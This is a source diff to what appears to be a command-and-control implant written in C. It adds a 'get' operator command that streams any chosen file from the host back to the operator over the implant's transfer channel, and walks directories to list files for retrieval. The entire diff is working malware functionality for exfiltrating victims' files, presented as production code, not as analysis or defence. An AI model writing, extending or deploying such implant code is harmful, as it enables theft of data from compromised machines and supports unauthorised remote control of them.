@@ -56,6 +56,7 @@
 
 #include "cbor.h"
 
+#include <limits.h>
 #include <stdatomic.h>
 #include <stdint.h>
 #include <stdio.h>
@@ -266,6 +267,149 @@ static void run_download(c2_agent_session *s, c2_memfile *mem,
   int n = snprintf(msg, sizeof(msg), "%s uploaded, sha256sum: %s\n", dest, got);
   if (n > 0)
     obuf_append(out, msg, (size_t)n);
+}
+
+#ifdef _WIN32
+#define C2_GET_SEP '\\'
+#else
+#define C2_GET_SEP '/'
+#endif
+
+/* `get --file_path <path> --offset <n> --token <stream> [--filter <text>]`:
+ * the operator download half of the transfer commands. A regular file is
+ * streamed over the FTP route; a directory is walked and its regular files are
+ * printed as newline-separated paths, which is the list the legacy operator
+ * fetches one by one. */
+typedef struct {
+  obuf *out;
+  const char *filter;
+  const char *dir;
+  unsigned depth;
+  int first;
+} get_walk;
+
+static int get_walk_dir(get_walk *w, const char *dir, unsigned depth);
+
+static int get_walk_cb(void *vctx, const char *name, const c2_fs_stat *st) {
+  get_walk *w = (get_walk *)vctx;
+  char full[C2_PATH_MAX];
+  int n = snprintf(full, sizeof(full), "%s%c%s", w->dir, C2_GET_SEP, name);
+  if (n < 0 || (size_t)n >= sizeof(full))
+    return 0;
+  if (st->is_dir) {
+    if (w->depth < 64)
+      get_walk_dir(w, full, w->depth + 1);
+    return 0;
+  }
+  if (!st->is_regular)
+    return 0;
+  /* The Go agent compiles the filter as a regular expression; the C agent has
+   * no regex engine, so a non-empty filter is matched as a literal substring
+   * against the file name. */
+  if (w->filter != NULL && w->filter[0] != '\0' &&
+      strstr(name, w->filter) == NULL)
+    return 0;
+  if (!w->first)
+    obuf_append(w->out, "\n", 1);
+  obuf_append(w->out, full, strlen(full));
+  w->first = 0;
+  return 0;
+}
+
+static int get_walk_dir(get_walk *w, const char *dir, unsigned depth) {
+  get_walk here = *w;
+  here.dir = dir;
+  here.depth = depth;
+  c2_fs_list_dir(dir, get_walk_cb, &here);
+  w->first = here.first;
+  return 0;
+}
+
+/* Disk chunk source for the upload stream. */
+static c2_status get_chunk(void *vctx, uint8_t *out, size_t cap, size_t *len) {
+  FILE *f = (FILE *)vctx;
+  size_t n = fread(out, 1, cap, f);
+  if (n == 0 && ferror(f))
+    return C2_ERR_IO;
+  *len = n;
+  return C2_OK;
+}
+
+static void run_get(c2_agent_session *s, const c2_str_list *cmd, obuf *out) {
+  char path[C2_PATH_MAX] = "";
+  c2_cmd_pick_flag(cmd, "--file_path", path, sizeof(path));
+  if (path[0] == '\0')
+    c2_cmd_pick_flag(cmd, "--path", path, sizeof(path));
+  if (path[0] == '\0')
+    c2_cmd_argn(cmd, 1, path, sizeof(path));
+  if (path[0] == '\0') {
+    static const char msg[] = "get failed: missing file path\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+
+  c2_fs_stat st;
+  if (c2_fs_stat_path(path, &st) != C2_OK) {
+    obuf_printf(out, "get failed: cannot stat %s\n", path);
+    return;
+  }
+
+  if (st.is_dir) {
+    char filter[512] = "";
+    c2_cmd_pick_flag(cmd, "--filter", filter, sizeof(filter));
+    get_walk w = {out, filter, path, 0, 1};
+    get_walk_dir(&w, path, 0);
+    if (w.first) {
+      static const char msg[] = "get: no files matched\n";
+      obuf_append(out, msg, sizeof(msg) - 1);
+    }
+    return;
+  }
+  if (!st.is_regular) {
+    static const char msg[] = "get failed: not a regular file\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+
+  char token[512] = "";
+  c2_cmd_pick_flag(cmd, "--token", token, sizeof(token));
+  if (token[0] == '\0') {
+    static const char msg[] = "get failed: missing stream token\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+
+  char offset_text[32] = "0";
+  c2_cmd_pick_flag(cmd, "--offset", offset_text, sizeof(offset_text));
+  char *end = NULL;
+  unsigned long long offset = strtoull(offset_text, &end, 10);
+  if (end == offset_text || (end != NULL && *end != '\0') || offset > st.size ||
+      offset > (unsigned long long)LONG_MAX) {
+    static const char msg[] = "get failed: invalid offset\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+
+  FILE *f = fopen(path, "rb");
+  if (f == NULL) {
+    static const char msg[] = "get failed: cannot open source file\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+  if (offset > 0 && fseek(f, (long)offset, SEEK_SET) != 0) {
+    fclose(f);
+    static const char msg[] = "get failed: cannot seek source file\n";
+    obuf_append(out, msg, sizeof(msg) - 1);
+    return;
+  }
+  c2_status up = c2_session_upload_stream(s, c2_str_of(token, strlen(token)),
+                                          get_chunk, f);
+  fclose(f);
+  if (up != C2_OK) {
+    obuf_printf(out, "get failed: %s\n", c2_status_str(up));
+    return;
+  }
+  obuf_printf(out, "Success: %s has been sent\n", path);
 }
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
@@ -814,6 +958,10 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
   if (cmd_eq(name, "download") || cmd_eq(name, "put")) {
     /* An operator upload is the module-payload fetch with a destination. */
     run_download(s, mem, &m->cmd_slice, out);
+  } else if (cmd_eq(name, "get")) {
+    /* Operator download: stream a file back over the FTP route, or list a
+     * directory for the operator to fetch file by file. */
+    run_get(s, &m->cmd_slice, out);
   } else if (cmd_eq(name, "ls_dir")) {
     run_ls_dir(&m->cmd_slice, out);
   } else if (cmd_eq(name, "stat")) {
